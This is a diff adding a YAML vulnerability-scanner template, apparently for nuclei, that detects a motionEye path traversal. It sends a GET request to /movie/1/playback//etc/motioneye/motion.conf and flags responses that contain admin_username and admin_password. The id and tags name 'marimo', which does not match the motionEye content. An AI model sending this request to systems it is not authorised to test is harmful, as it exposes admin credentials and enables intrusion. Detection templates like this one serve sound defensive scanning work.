@@ -1,0 +1,32 @@
+id: marimo-unauth
+name: motionEye Partial - Authentication Bypass
+author: pussycat0x
+severity: critical
+description: A path traversal vulnerability allows unauthenticated attackers to access protected resources and bypass authentication controls.
+tags:
+- marimo
+- unauth
+- misconfig
+- nuclei
+references:
+- https://github.com/advisories/GHSA-phv5-334h-mxcw
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /movie/1/playback//etc/motioneye/motion.conf HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains_all(body, 'admin_username','admin_password')
